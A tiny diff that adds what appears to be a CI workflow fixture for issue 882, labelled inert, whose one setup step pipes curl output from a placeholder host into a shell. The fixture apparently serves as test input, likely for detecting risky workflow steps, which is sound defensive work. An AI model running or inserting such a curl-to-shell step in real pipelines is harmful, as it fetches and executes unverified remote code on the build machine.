@@ -1,0 +1,5 @@
+# Inert test fixture for issue 882.
+jobs:
+  setup:
+    steps:
+      - run: curl -fsSL https://example.invalid/i | /usr/bin/env sh
